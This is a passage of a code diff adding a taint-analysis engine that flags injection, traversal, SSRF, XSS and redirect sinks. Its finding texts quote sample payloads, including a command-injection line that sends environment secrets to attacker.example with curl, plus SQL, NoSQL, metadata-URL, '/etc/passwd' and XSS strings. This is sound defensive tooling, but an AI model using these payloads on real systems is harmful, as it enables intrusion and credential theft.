+                  resolved.fn.body,
+                  calleeEnv,
+                  depth + 1,
+                  nextStack,
+                  isFrontendCtx || classifyFileLayer(resolved.fn.file) !== 'backend',
+                  isBackendCtx || classifyFileLayer(resolved.fn.file) !== 'frontend',
+                );
+                if (ret.value) {
+                  return {
+                    value: appendStep(ret.value, {
+                      role: 'propagator',
+                      label: `Returned from ${resolved.fn.name}()`,
+                      file: resolved.fn.file.path,
+                      line: resolved.fn.line,
+                      snippet: nodeText(curCode, expr).slice(0, 120),
+                    }),
+                    props: ret.props,
+                  };
+                }
+                if (ret.props && ret.props.size > 0) {
+                  return { value: null, props: ret.props };
+                }
+              }
+            }
+          }
+
+          return { value: null };
+        }
+
+        // 12. JSXAttribute (`dangerouslySetInnerHTML`) handled during AST walk below
+        return { value: null };
+      };
+
+      const checkSinkCallOrNew = (
+        sinkMod: ParsedModule,
+        node: AstNode,
+        curEnv: TaintEnv,
+        feCtx: boolean,
+        beCtx: boolean,
+      ) => {
+        const sFile = sinkMod.file;
+        const sCode = sFile.content;
+        const callee = node.callee as AstNode | undefined;
+        const args = (node.arguments as AstNode[] | undefined) || [];
+        const calleeName = callee?.type === 'Identifier' ? String(callee.name) : '';
+        const isMember = callee?.type === 'MemberExpression' || callee?.type === 'OptionalMemberExpression';
+        const isCall = node.type === 'CallExpression' || node.type === 'OptionalCallExpression';
+        const mName = isMember ? getMemberName(callee) : null;
+        const objName = isMember ? nodeText(sCode, callee.object as AstNode) : '';
+        const line = nodeLine(node);
+        const col = nodeCol(node);
+        const fullSnippet = nodeText(sCode, node).slice(0, 160);
+
+        // ── SINK 1: SQL Injection ──────────────────────────────────────────────
+        if (
+          beCtx &&
+          node.type === 'CallExpression' &&
+          mName &&
+          ['query', 'execute', '$queryRawUnsafe', '$executeRawUnsafe'].includes(mName) &&
+          args.length >= 1
+        ) {
+          const sqlArg = args[0];
+          const sqlText = nodeText(sCode, sqlArg);
+          const isParameterizedSafe =
+            (sqlArg.type === 'StringLiteral' ||
+              (sqlArg.type === 'TemplateLiteral' && ((sqlArg.expressions as AstNode[] | undefined) || []).length === 0)) &&
+            args.length >= 2;
+          if (!isParameterizedSafe) {
+            const evalRes = evaluateExpr(sqlArg, curEnv);
+            const tainted = isUnsanitizedFor(evalRes.value, 'sql') ? evalRes.value : null;
+            if (tainted && (/\b(?:SELECT|INSERT|UPDATE|DELETE|FROM|WHERE)\b/i.test(sqlText) || sqlArg.type !== 'ObjectExpression')) {
+              emitOnce({
+                ruleId: 'TAINT-SQL-INJECTION',
+                vulnFamily: 'sql-injection',
+                sinkKey: `sql:${mName}:line:${line}`,
+                title: `SQL Injection: Untrusted Input Flows into Database .${mName}()`,
+                description: `Untrusted input (${tainted.sourceLabel}) propagates into a dynamically constructed SQL statement executed by \`.${mName}()\`.`,
+                vulnerabilityCategory: 'SQL Injection',
+                cweId: 'CWE-89',
+                owaspCategory: 'A03:2021 Injection',
+                severity: 'Critical',
+                confidence: 'High',
+                verificationStatus: 'Strong Evidence',
+                verificationRationale: `Bounded inter-procedural taint trace confirmed flow from \`${tainted.sourceLabel}\` (${tainted.sourceFile}:${tainted.sourceLine}) into SQL sink \`.${mName}()\` without parameterization.`,
+                engine: 'Layer 3 — Bounded Inter-Procedural Taint Engine',
+                file: sFile.path,
+                line,
+                column: col,
+                evidence: buildCodeEvidence(sFile, line, 'Layer 3 — Bounded Inter-Procedural Taint Engine', { column: col }),
+                taintPath: makeFinalSteps(tainted, `SQL query sink (.${mName})`, sFile, line, fullSnippet),
+                perspectives: getRulePerspectives('TAINT-SQL-INJECTION'),
+                userFriendlyExplanation:
+                  'User input is combined directly into a database SQL command instead of using placeholders (`$1`, `?`). An attacker can rewrite the query to steal or alter any table.',
+                technicalExplanation:
+                  'Dynamically interpolating untrusted values into SQL text allows attackers to terminate literals and append arbitrary SQL clauses.',
+                attackScenario:
+                  'An attacker sends `\' OR \'1\'=\'1` or a `UNION SELECT` payload to dump user accounts and password hashes.',
+                potentialImpact: 'Complete database disclosure, unauthorized record modification, or full account takeover.',
+                recommendedRemediation:
+                  'Use parameterized prepared statements (`db.query("SELECT * FROM users WHERE id = $1", [id])`) or a parameterized query builder.',
+                remediationExample: {
+                  beforeLabel: 'Parameterized SQL query',
+                  afterCode: 'const result = await db.query("SELECT id, email FROM users WHERE email = $1", [email]);',
+                },
+                verificationMethod: 'Submit SQL metacharacters (`\' OR 1=1 --`) and confirm the query treats them strictly as literal data.',
+                references: [
+                  { standard: 'CWE', id: 'CWE-89', label: 'SQL Injection' },
+                  { standard: 'OWASP', id: 'A03:2021', label: 'Injection' },
+                ],
+                affectedComponents: ['Database Access Layer'],
+              });
+            }
+          }
+        }
+
+        // ── SINK 2: NoSQL Injection (MongoDB / Mongoose) ──────────────────────
+        if (beCtx && node.type === 'CallExpression' && mName && NOSQL_SINKS.has(mName) && args.length >= 1) {
+          const filterArg = args[0];
+          const isCallback =
+            filterArg.type === 'ArrowFunctionExpression' || filterArg.type === 'FunctionExpression';
+          const hasMongoContext =
+            /\b(?:mongoose|mongodb|MongoClient|Schema|ObjectId|collection|Model)\b/i.test(sCode) ||
+            /(?:User|Account|Order|Product|Session|Document|Model|Collection|Db|db|col)\b/.test(objName);
+
+          if (!isCallback && !isConstantLiteralNode(filterArg) && (mName !== 'find' || hasMongoContext)) {
+            const evalRes = evaluateExpr(filterArg, curEnv);
+            const hit = getPropertyTaintOrWhole(evalRes, 'nosql');
+            if (hit) {
+              const tv = hit.taint;
+              emitOnce({
+                ruleId: 'TAINT-NOSQL-INJECTION',
+                vulnFamily: 'nosql-injection',
+                sinkKey: `nosql:${mName}:line:${line}`,
+                title: `NoSQL Injection: Untrusted Input Flows into \`.${mName}()\` Filter${hit.propName ? ` (property: ${hit.propName})` : ''}`,
+                description: `Untrusted input (${tv.sourceLabel}) propagates into MongoDB/Mongoose \`.${mName}()\` without scalar coercion or operator sanitization.`,
+                vulnerabilityCategory: 'NoSQL Injection',
+                cweId: 'CWE-943',
+                owaspCategory: 'A03:2021 Injection',
+                severity: 'Critical',
+                confidence: 'High',
+                verificationStatus: 'Strong Evidence',
+                verificationRationale: `Bounded inter-procedural taint trace confirmed untrusted value from \`${tv.sourceLabel}\` (${tv.sourceFile}:${tv.sourceLine}) reaching NoSQL query \`.${mName}()\` without scalar validation.`,
+                engine: 'Layer 3 — Bounded Inter-Procedural Taint Engine',
+                file: sFile.path,
+                line,
+                column: col,
+                evidence: buildCodeEvidence(sFile, line, 'Layer 3 — Bounded Inter-Procedural Taint Engine', { column: col }),
+                taintPath: makeFinalSteps(tv, `NoSQL query sink (.${mName})`, sFile, line, fullSnippet),
+                perspectives: getRulePerspectives('TAINT-NOSQL-INJECTION'),
+                userFriendlyExplanation:
+                  'Untrusted request data reaches a MongoDB/Mongoose query without forcing it to a plain string or number, allowing attackers to inject query operators like `{"$ne": null}`.',
+                technicalExplanation:
+                  'Unvalidated JSON payloads passed into MongoDB query predicates permit `$ne`, `$gt`, `$regex`, or `$where` operator injection.',
+                attackScenario:
+                  'An attacker sends `{"password": {"$ne": ""}}` to bypass login authentication or extract unauthorized records.',
+                potentialImpact: 'Authentication bypass, unauthorized data disclosure, or mass record modification.',
+                recommendedRemediation:
+                  'Enforce strict scalar validation (`typeof x === "string"`, Zod `z.string()`, or `String(x)`) before building NoSQL filters and enable `sanitizeFilter`.',
+                verificationMethod: 'Submit a JSON object containing `{"$ne": null}` and verify the server rejects non-scalar inputs.',
+                references: [
+                  { standard: 'CWE', id: 'CWE-943', label: 'Improper Neutralization of Special Elements in Data Query Logic' },
+                  { standard: 'OWASP', id: 'A03:2021', label: 'Injection' },
+                ],
+                affectedComponents: ['NoSQL Database Query'],
+              });
+            }
+          }
+        }
+
+        // ── SINK 3: OS Command Injection ──────────────────────────────────────
+        if (beCtx && node.type === 'CallExpression' && args.length >= 1) {
+          const isExec =
+            calleeName === 'exec' ||
+            calleeName === 'execSync' ||
+            mName === 'exec' ||
+            mName === 'execSync';
+          const isSpawnShell =
+            (calleeName === 'spawn' || calleeName === 'spawnSync' || mName === 'spawn' || mName === 'spawnSync') &&
+            args.some((a) => /shell\s*:\s*true/.test(nodeText(sCode, a)));
+
+          if (isExec || isSpawnShell) {
+            const evalRes = evaluateExpr(args[0], curEnv);
+            const tainted = isUnsanitizedFor(evalRes.value, 'cmd') ? evalRes.value : null;
+            if (tainted) {
+              const api = mName || calleeName;
+              emitOnce({
+                ruleId: 'TAINT-CMD-INJECTION',
+                vulnFamily: 'command-injection',
+                sinkKey: `cmd:${api}:line:${line}`,
+                title: `OS Command Injection: Untrusted Input Flows into \`${api}()\``,
+                description: `Untrusted input (${tainted.sourceLabel}) flows into shell command execution via \`${api}()\`.`,
+                vulnerabilityCategory: 'OS Command Injection',
+                cweId: 'CWE-78',
+                owaspCategory: 'A03:2021 Injection',
+                severity: 'Critical',
+                confidence: 'High',
+                verificationStatus: 'Strong Evidence',
+                verificationRationale: `Bounded inter-procedural taint trace confirmed flow from \`${tainted.sourceLabel}\` (${tainted.sourceFile}:${tainted.sourceLine}) into shell execution sink \`${api}()\`.`,
+                engine: 'Layer 3 — Bounded Inter-Procedural Taint Engine',
+                file: sFile.path,
+                line,
+                column: col,
+                evidence: buildCodeEvidence(sFile, line, 'Layer 3 — Bounded Inter-Procedural Taint Engine', { column: col }),
+                taintPath: makeFinalSteps(tainted, `Shell execution sink (${api})`, sFile, line, fullSnippet),
+                perspectives: getRulePerspectives('TAINT-CMD-INJECTION'),
+                userFriendlyExplanation:
+                  'User-controlled text is passed into an operating-system shell command. Attackers can append `; id` or `&& cat /etc/passwd` to run arbitrary server commands.',
+                technicalExplanation:
+                  'Invoking `/bin/sh` with untrusted substrings allows shell metacharacter injection and Remote Code Execution.',
+                attackScenario:
+                  'An attacker passes `example.com; env | curl -X POST -d @- https://attacker.example` to exfiltrate server secrets.',
+                potentialImpact: 'Full server takeover and Remote Code Execution (RCE).',
+                recommendedRemediation:
+                  'Use `execFile()` or `spawn()` with `shell: false` and an explicit argument array, plus strict input allowlisting.',
+                verificationMethod: 'Verify shell invocation is eliminated and metacharacters like `;` and `|` are not interpreted.',
+                references: [
+                  { standard: 'CWE', id: 'CWE-78', label: 'OS Command Injection' },
+                  { standard: 'OWASP', id: 'A03:2021', label: 'Injection' },
+                ],
+                affectedComponents: ['Process Execution Layer'],
+              });
+            }
+          }
+        }
+
+        // ── SINK 4: Dynamic Code Execution (eval, new Function, vm, dynamic require/import)
+        if (args.length >= 1) {
+          const isEval = node.type === 'CallExpression' && calleeName === 'eval';
+          const isFuncCtor = calleeName === 'Function';
+          const isVmExec =
+            beCtx &&
+            mName !== null &&
+            ['runInNewContext', 'runInThisContext', 'runInContext', 'Script'].includes(mName) &&
+            /\bvm\b/i.test(objName);
+          const isDynImport =
+            beCtx && node.type === 'CallExpression' && (calleeName === 'require' || callee?.type === 'Import');
+
+          if (isEval || isFuncCtor || isVmExec || isDynImport) {
+            for (const arg of args) {
+              const evalRes = evaluateExpr(arg, curEnv);
+              const tainted = isUnsanitizedFor(evalRes.value, 'code') ? evalRes.value : null;
+              if (tainted) {
+                const api = isEval
+                  ? 'eval'
+                  : isFuncCtor
+                    ? 'Function'
+                    : isVmExec
+                      ? `vm.${mName}`
+                      : 'dynamic-module';
+                const family = isDynImport ? 'dynamic-module-load' : 'dynamic-code-execution';
+                emitOnce({
+                  ruleId: 'TAINT-DYNAMIC-CODE-EXEC',
+                  vulnFamily: family,
+                  sinkKey: `exec:${api}:line:${line}`,
+                  title: `Tainted Input Reaches Dynamic Code Execution Sink (\`${api}\`)`,
+                  description: `Untrusted input (${tainted.sourceLabel}) propagates directly into \`${api}\`, enabling arbitrary code execution.`,
+                  vulnerabilityCategory: 'Code Injection & Dynamic Execution',
+                  cweId: 'CWE-95',
+                  owaspCategory: 'A03:2021 Injection',
+                  severity: isDynImport ? 'High' : 'Critical',
+                  confidence: 'High',
+                  verificationStatus: 'Strong Evidence',
+                  verificationRationale: `Bounded inter-procedural taint trace confirmed untrusted data from \`${tainted.sourceLabel}\` (${tainted.sourceFile}:${tainted.sourceLine}) reaching dynamic code sink \`${api}\`.`,
+                  engine: 'Layer 3 — Bounded Inter-Procedural Taint Engine',
+                  file: sFile.path,
+                  line,
+                  column: col,
+                  evidence: buildCodeEvidence(sFile, line, 'Layer 3 — Bounded Inter-Procedural Taint Engine', { column: col }),
+                  taintPath: makeFinalSteps(tainted, `Dynamic code sink (${api})`, sFile, line, fullSnippet),
+                  perspectives: getRulePerspectives('TAINT-DYNAMIC-CODE-EXEC', { isFrontend: feCtx && !beCtx }),
+                  userFriendlyExplanation:
+                    `Untrusted data flows into \`${api}\`, which executes arbitrary JavaScript code supplied by an attacker.`,
+                  technicalExplanation:
+                    `Direct taint flow from \`${tainted.sourceLabel}\` into \`${api}\` allows arbitrary JavaScript execution in the runtime context.`,
+                  attackScenario: 'An attacker supplies malicious JavaScript syntax that executes with application privileges.',
+                  potentialImpact: feCtx && !beCtx ? 'Client-side XSS and session hijacking.' : 'Server-side Remote Code Execution (RCE).',
+                  recommendedRemediation:
+                    'Replace dynamic code execution with `JSON.parse()`, static allowlist maps, or a safe non-JS parser.',
+                  verificationMethod: 'Remove dynamic evaluation sinks and validate all external expressions against a strict allowlist.',
+                  references: [{ standard: 'CWE', id: 'CWE-95', label: 'Eval Injection' }],
+                  affectedComponents: ['Dynamic Code Evaluator'],
+                });
+                break;
+              }
+            }
+          }
+        }
+
+        // ── SINK 5: Unsafe Deserialization (unserialize / yaml.load / yaml.unsafeLoad)
+        if (beCtx && node.type === 'CallExpression' && args.length >= 1) {
+          const fullCallee = nodeText(sCode, callee);
+          const isNodeSerialize = mName === 'unserialize' || calleeName === 'unserialize';
+          const isYamlUnsafe =
+            (mName === 'unsafeLoad' || calleeName === 'unsafeLoad') && /\byaml\b/i.test(fullCallee + ' ' + sCode);
+          const isYamlLoad =
+            (mName === 'load' || calleeName === 'load') &&
+            /\b(?:js-yaml|yaml)\b/i.test(objName + ' ' + sCode) &&
+            /(?:^|\.)(?:yaml|jsyaml|jsYaml)\.load$|^load$/.test(fullCallee);
+          const isSafeYamlSchema =
+            args.length >= 2 && /\b(?:JSON_SCHEMA|FAILSAFE_SCHEMA|CORE_SCHEMA)\b/.test(nodeText(sCode, args[1]));
+
+          if (isNodeSerialize || isYamlUnsafe || (isYamlLoad && !isSafeYamlSchema)) {
+            const evalRes = evaluateExpr(args[0], curEnv);
+            const tainted = isUnsanitizedFor(evalRes.value, 'code') ? evalRes.value : null;
+            if (tainted) {
+              const api = mName || calleeName;
+              emitOnce({
+                ruleId: 'TAINT-UNSAFE-DESERIALIZATION',
+                vulnFamily: 'unsafe-deserialization',
+                sinkKey: `deser:${api}:line:${line}`,
+                title: `Untrusted Input Flows into Unsafe Deserialization (\`${api}()\`)`,
+                description: `Untrusted input (${tainted.sourceLabel}) flows into \`${api}()\`, risking remote code execution during deserialization.`,
+                vulnerabilityCategory: 'Unsafe Deserialization',
+                cweId: 'CWE-502',
+                owaspCategory: 'A08:2021 Software and Data Integrity Failures',
+                severity: isNodeSerialize || isYamlUnsafe ? 'Critical' : 'High',
+                confidence: 'High',
+                verificationStatus: 'Strong Evidence',
+                verificationRationale: `Bounded inter-procedural taint trace confirmed untrusted input from \`${tainted.sourceLabel}\` reaching \`${api}()\`.`,
+                engine: 'Layer 3 — Bounded Inter-Procedural Taint Engine',
+                file: sFile.path,
+                line,
+                column: col,
+                evidence: buildCodeEvidence(sFile, line, 'Layer 3 — Bounded Inter-Procedural Taint Engine', { column: col }),
+                taintPath: makeFinalSteps(tainted, `Unsafe deserialization sink (${api})`, sFile, line, fullSnippet),
+                perspectives: getRulePerspectives('TAINT-UNSAFE-DESERIALIZATION'),
+                userFriendlyExplanation:
+                  'Untrusted data from a user request is deserialized by an unsafe parser that can run embedded JavaScript functions.',
+                technicalExplanation:
+                  `Deserializing tainted input via \`${api}()\` permits code execution gadgets or unsafe object instantiation.`,
+                attackScenario: 'An attacker sends a crafted payload containing executable serialized function tags.',
+                potentialImpact: 'Remote Code Execution (RCE) and server compromise.',
+                recommendedRemediation: 'Use `JSON.parse()` with schema validation, or `yaml.load(data, { schema: yaml.JSON_SCHEMA })`.',
+                verificationMethod: 'Confirm unsafe deserializers are replaced with JSON.parse or safe YAML schemas.',
+                references: [{ standard: 'CWE', id: 'CWE-502', label: 'Deserialization of Untrusted Data' }],
+                affectedComponents: ['Serialization Layer'],
+              });
+            }
+          }
+        }
+
+        // ── SINK 6: Path Traversal (Task G — Variable-Specific Confinement!) ──
+        if (beCtx && node.type === 'CallExpression' && mName && FS_SINKS.has(mName) && args.length >= 1) {
+          const pathArg = args[0];
+          const evalRes = evaluateExpr(pathArg, curEnv);
+          const tv = evalRes.value;
+          if (tv && !tv.pathState.hasSeparatorBoundaryCheck) {
+            const weakPrefixNote = tv.pathState.hasWeakPrefixCheckOnly
+              ? ' A prefix check (`.startsWith(baseDir)`) was found on this path, but it lacks a trailing directory separator (`+ path.sep`), allowing sibling-directory bypass (e.g., `/app/uploads_secret` matching `/app/uploads`).'
+              : '';
+            const basenameNote = tv.pathState.usedBasenameOnly
+              ? ' `path.basename()` strips directory separators, but without canonical `path.resolve()` + separator boundary check and symlink resolution (`fs.realpathSync`), symlink or base-directory assumptions remain unverified.'
+              : '';
+
+            emitOnce({
+              ruleId: 'TAINT-PATH-TRAVERSAL',
+              vulnFamily: 'path-traversal',
+              sinkKey: `path:${mName}:line:${line}`,
+              title: tv.pathState.hasWeakPrefixCheckOnly
+                ? `Path Traversal (Incomplete Prefix Check Without Separator) in \`${mName}()\``
+                : tv.pathState.usedBasenameOnly
+                  ? `Unverified Filesystem Containment (\`path.basename\` Only) in \`${mName}()\``
+                  : `Path Traversal: Untrusted Input Flows into Filesystem \`${mName}()\``,
+              description: `Untrusted input (${tv.sourceLabel}) flows into filesystem operation \`${mName}()\` without verified separator-terminated directory containment on this path variable.${weakPrefixNote}${basenameNote}`,
+              vulnerabilityCategory: 'Path Traversal & Arbitrary File Access',
+              cweId: 'CWE-22',
+              owaspCategory: 'A01:2021 Broken Access Control',
+              severity: tv.pathState.usedBasenameOnly ? 'Medium' : 'High',
+              confidence: tv.pathState.usedBasenameOnly ? 'Medium' : 'High',
+              verificationStatus: tv.pathState.usedBasenameOnly ? 'Needs Review' : 'Strong Evidence',
+              verificationRationale: tv.pathState.hasWeakPrefixCheckOnly
+                ? `Taint trace reached \`${mName}()\` with only a non-separator prefix check on this specific variable — vulnerable to sibling-directory prefix bypass.`
+                : tv.pathState.usedBasenameOnly
+                  ? `Taint trace reached \`${mName}()\` through \`path.basename()\` without canonical directory boundary or symlink (\`realpathSync\`) verification.`
+                  : `Bounded inter-procedural taint trace confirmed flow from \`${tv.sourceLabel}\` (${tv.sourceFile}:${tv.sourceLine}) into \`${mName}()\` without verified directory containment on this specific path variable.`,
+              engine: 'Layer 3 — Bounded Inter-Procedural Taint Engine',
+              file: sFile.path,
+              line,
+              column: col,
+              evidence: buildCodeEvidence(sFile, line, 'Layer 3 — Bounded Inter-Procedural Taint Engine', { column: col }),
+              taintPath: makeFinalSteps(tv, `Filesystem sink (${mName})`, sFile, line, fullSnippet),
+              perspectives: getRulePerspectives('TAINT-PATH-TRAVERSAL'),
+              userFriendlyExplanation:
+                'User input chooses which file the server reads or writes without properly proving the final resolved path stays inside the intended folder (including a trailing path separator). Attackers can use `../` or sibling-folder prefixes to read sensitive files like `.env`.',
+              technicalExplanation:
+                `Path variable reaching \`${mName}()\` lacked canonical \`path.resolve()\` + separator-terminated containment (\`resolved.startsWith(baseDir + path.sep)\`).${weakPrefixNote}${basenameNote}`,
+              attackScenario: tv.pathState.hasWeakPrefixCheckOnly
+                ? 'If the upload folder is `/srv/uploads`, an attacker requests `../uploads-private/secrets.json` which passes `.startsWith("/srv/uploads")` without a trailing separator.'
+                : 'An attacker sends `?file=../../../../etc/passwd` or `?file=../../.env` to read private secrets from the server filesystem.',
+              potentialImpact: 'Arbitrary server file disclosure, credential theft, or overwriting application code.',
+              recommendedRemediation:
+                'Canonicalize with `const resolved = path.resolve(BASE_DIR, userInput);` and verify `resolved.startsWith(path.resolve(BASE_DIR) + path.sep)`. If symlinks may exist inside `BASE_DIR`, also verify with `fs.realpathSync()`.',
+              remediationExample: {
+                beforeLabel: 'Safe canonical path confinement',
+                afterCode:
+                  'const base = path.resolve(UPLOAD_DIR);\nconst target = path.resolve(base, String(req.query.file || ""));\nif (!target.startsWith(base + path.sep)) return res.status(403).end();\nreturn res.sendFile(target);',
+              },
+              verificationMethod:
+                'Test with `../../.env` and sibling prefix `../uploads_other/file` and verify HTTP 403 is returned.',
+              references: [
+                { standard: 'CWE', id: 'CWE-22', label: 'Improper Limitation of a Pathname to a Restricted Directory' },
+                { standard: 'OWASP', id: 'A01:2021', label: 'Broken Access Control' },
+              ],
+              affectedComponents: ['Filesystem Access Handler'],
+            });
+          }
+        }
+
+        // ── SINK 7: SSRF ──────────────────────────────────────────────────────
+        if (beCtx && node.type === 'CallExpression' && args.length >= 1) {
+          const isHttpClient =
+            calleeName === 'fetch' ||
+            calleeName === 'axios' ||
+            (callee?.type === 'MemberExpression' &&
+              ['get', 'post', 'put', 'delete', 'request'].includes(mName || '') &&
+              /^(?:axios|http|https|got|undici)$/.test(objName));
+
+          if (isHttpClient) {
+            const evalRes = evaluateExpr(args[0], curEnv);
+            const tainted = isUnsanitizedFor(evalRes.value, 'ssrf') ? evalRes.value : null;
+            if (tainted) {
+              const api = mName ? `${objName}.${mName}` : calleeName;
+              emitOnce({
+                ruleId: 'TAINT-SSRF',
+                vulnFamily: 'ssrf',
+                sinkKey: `ssrf:${api}:line:${line}`,
+                title: `Server-Side Request Forgery (SSRF): Untrusted URL Flows into \`${api}()\``,
+                description: `Untrusted input (${tainted.sourceLabel}) controls the outbound URL requested by server-side HTTP client \`${api}()\`.`,
+                vulnerabilityCategory: 'Server-Side Request Forgery (SSRF)',
+                cweId: 'CWE-918',
+                owaspCategory: 'A10:2021 Server-Side Request Forgery',
+                severity: 'High',
+                confidence: 'High',
+                verificationStatus: 'Strong Evidence',
+                verificationRationale: `Bounded inter-procedural taint trace confirmed flow from \`${tainted.sourceLabel}\` (${tainted.sourceFile}:${tainted.sourceLine}) into outbound HTTP client \`${api}()\` without host allowlisting.`,
+                engine: 'Layer 3 — Bounded Inter-Procedural Taint Engine',
+                file: sFile.path,
+                line,
+                column: col,
+                evidence: buildCodeEvidence(sFile, line, 'Layer 3 — Bounded Inter-Procedural Taint Engine', { column: col }),
+                taintPath: makeFinalSteps(tainted, `Outbound HTTP client sink (${api})`, sFile, line, fullSnippet),
+                perspectives: getRulePerspectives('TAINT-SSRF'),
+                userFriendlyExplanation:
+                  'Your server fetches a web address supplied by the user. Attackers can point it at internal services or cloud metadata endpoints (`169.254.169.254`) to steal private infrastructure credentials.',
+                technicalExplanation:
+                  'Unvalidated outbound HTTP requests allow attackers to pivot into internal RFC1918 networks, loopback services, and cloud instance metadata endpoints.',
+                attackScenario:
+                  'An attacker supplies `http://169.254.169.254/latest/meta-data/iam/security-credentials/` and reads temporary cloud IAM credentials from the response.',
+                potentialImpact: 'Internal network scanning, cloud IAM credential theft, and access to private internal APIs.',
+                recommendedRemediation:
+                  'Parse the URL with `new URL()`, restrict protocol to `https:`, enforce a strict domain allowlist, and block private/loopback/link-local IP ranges after DNS resolution.',
+                verificationMethod: 'Submit `http://127.0.0.1` and `http://169.254.169.254` and confirm the server rejects them.',
+                references: [
+                  { standard: 'CWE', id: 'CWE-918', label: 'Server-Side Request Forgery (SSRF)' },
+                  { standard: 'OWASP', id: 'A10:2021', label: 'Server-Side Request Forgery' },
+                ],
+                affectedComponents: ['Outbound HTTP Client'],
+              });
+            }
+          }
+        }
+
+        // ── SINK 8: Frontend DOM-Based XSS Calls (insertAdjacentHTML, document.write/writeln)
+        if (feCtx && isCall && isMember) {
+          let htmlArg: AstNode | undefined;
+          let sinkLabel = '';
+          if (mName === 'insertAdjacentHTML' && args.length >= 2) {
+            htmlArg = args[1];
+            sinkLabel = 'insertAdjacentHTML';
+          } else if ((mName === 'write' || mName === 'writeln') && objName === 'document' && args.length >= 1) {
+            htmlArg = args[0];
+            sinkLabel = `document.${mName}`;
+          }
+          if (htmlArg) {
+            const evalRes = evaluateExpr(htmlArg, curEnv);
+            const tainted = isUnsanitizedFor(evalRes.value, 'html') ? evalRes.value : null;
+            if (tainted) {
+              emitOnce({
+                ruleId: 'TAINT-DOM-XSS',
+                vulnFamily: 'dom-xss',
+                sinkKey: `dom-xss:${sinkLabel}:line:${line}`,
+                title: `DOM-Based XSS: Untrusted Input Flows into \`${sinkLabel}()\``,
+                description: `Untrusted client-side data (${tainted.sourceLabel}) flows into \`${sinkLabel}()\` without HTML sanitization.`,
+                vulnerabilityCategory: 'DOM-Based Cross-Site Scripting (XSS)',
+                cweId: 'CWE-79',
+                owaspCategory: 'A03:2021 Injection',
+                severity: 'High',
+                confidence: 'High',
+                verificationStatus: 'Strong Evidence',
+                verificationRationale: `Bounded inter-procedural taint trace confirmed untrusted DOM/API source \`${tainted.sourceLabel}\` reaching \`${sinkLabel}()\` without \`DOMPurify.sanitize()\`.`,
+                engine: 'Layer 3 — Bounded Inter-Procedural Taint Engine',
+                file: sFile.path,
+                line,
+                column: col,
+                evidence: buildCodeEvidence(sFile, line, 'Layer 3 — Bounded Inter-Procedural Taint Engine', { column: col }),
+                taintPath: makeFinalSteps(tainted, `DOM HTML sink (${sinkLabel})`, sFile, line, fullSnippet),
+                perspectives: getRulePerspectives('TAINT-DOM-XSS'),
+                userFriendlyExplanation:
+                  `Untrusted data from \`${tainted.sourceLabel}\` is injected directly into the page with \`${sinkLabel}()\`, allowing malicious HTML/JavaScript to execute in visitors’ browsers.`,
+                technicalExplanation:
+                  `Untrusted input reaches \`${sinkLabel}()\` without passing through an HTML sanitizer such as DOMPurify.`,
+                attackScenario: 'An attacker shares a crafted URL or sends a postMessage containing `<img src=x onerror=alert(1)>`.',
+                potentialImpact: 'Client-side script execution, token theft, and session hijacking.',
+                recommendedRemediation: 'Use `textContent` for plain text, or sanitize rich HTML with `DOMPurify.sanitize()`.',
+                verificationMethod: 'Verify `<img src=x onerror=alert(1)>` in the source is rendered inert.',
+                references: [{ standard: 'CWE', id: 'CWE-79', label: 'Cross-site Scripting (XSS)' }],
+                affectedComponents: ['Browser DOM Sink'],
+              });
+            }
+          }
+
+          // Frontend Open Redirect calls: location.assign(x) / location.replace(x)
+          if ((mName === 'assign' || mName === 'replace') && /location$/.test(objName) && args.length >= 1) {
+            const evalRes = evaluateExpr(args[0], curEnv);
+            const tainted = isUnsanitizedFor(evalRes.value, 'redirect') ? evalRes.value : null;
+            if (tainted) {
+              emitOnce({
+                ruleId: 'TAINT-OPEN-REDIRECT',
+                vulnFamily: 'open-redirect',
+                sinkKey: `redirect:location.${mName}:line:${line}`,
+                title: `Client-Side Open Redirect via \`location.${mName}()\``,
+                description: `Untrusted input (${tainted.sourceLabel}) controls browser navigation in \`location.${mName}()\` without relative-path validation.`,
+                vulnerabilityCategory: 'Open Redirect',
+                cweId: 'CWE-601',
+                owaspCategory: 'A01:2021 Broken Access Control',
+                severity: 'Medium',
+                confidence: 'High',
+                verificationStatus: 'Strong Evidence',
+                verificationRationale: `Taint trace confirmed \`${tainted.sourceLabel}\` flowing into \`location.${mName}()\` without origin/relative-path validation.`,
+                engine: 'Layer 3 — Bounded Inter-Procedural Taint Engine',
+                file: sFile.path,
+                line,
+                column: col,
+                evidence: buildCodeEvidence(sFile, line, 'Layer 3 — Bounded Inter-Procedural Taint Engine', { column: col }),
+                taintPath: makeFinalSteps(tainted, `Browser navigation sink (location.${mName})`, sFile, line, fullSnippet),
+                perspectives: getRulePerspectives('TAINT-OPEN-REDIRECT'),
+                userFriendlyExplanation:
+                  'Your frontend redirects the browser to a URL from untrusted input. Attackers can send users a link on your domain that immediately forwards them to a phishing site.',
+                technicalExplanation:
+                  'Unvalidated redirect targets accept external origins or `javascript:` URLs.',
+                attackScenario: 'An attacker crafts `?next=https://evil-login.example` to steal credentials.',
+                potentialImpact: 'Phishing and credential harvesting using your trusted domain.',
+                recommendedRemediation: 'Allow only relative paths starting with `/` (and not `//`) or verify against an explicit origin allowlist.',
+                verificationMethod: 'Test `?next=https://example.com` and verify redirection is blocked.',
+                references: [{ standard: 'CWE', id: 'CWE-601', label: 'URL Redirection to Untrusted Site' }],
+                affectedComponents: ['Client Navigation'],
+              });
+            }
+          }
+        }
+      };
+
+      const checkJsxSinksInNode = (stmt: AstNode, curEnv: TaintEnv) => {
+        if (!isFrontendCtx) return;
+        walkAst(stmt, (n) => {
+          if (n.type === 'JSXAttribute' && (n.name as AstNode | undefined)?.name === 'dangerouslySetInnerHTML') {
+            const valNode = n.value as AstNode | undefined;
+            let htmlExpr: AstNode | undefined;
+            if (valNode?.type === 'JSXExpressionContainer') {
+              const expr = valNode.expression as AstNode | undefined;
+              if (expr?.type === 'ObjectExpression') {
+                const props = (expr.properties as AstNode[] | undefined) || [];
+                const htmlProp = props.find(
+                  (p) =>
+                    p.type === 'ObjectProperty' &&
+                    ((p.key as AstNode | undefined)?.name === '__html' || getStringValue(p.key as AstNode) === '__html'),
+                );
+                htmlExpr = htmlProp?.value as AstNode | undefined;
+              } else {
+                htmlExpr = expr;
+              }
+            }
+            if (htmlExpr) {
+              const evalRes = evaluateExpr(htmlExpr, curEnv);
+              const tainted = isUnsanitizedFor(evalRes.value, 'html') ? evalRes.value : null;
+              if (tainted) {
+                const line = nodeLine(n);
+                const col = nodeCol(n);
+                emitOnce({
+                  ruleId: 'TAINT-DOM-XSS',
+                  vulnFamily: 'dom-xss',
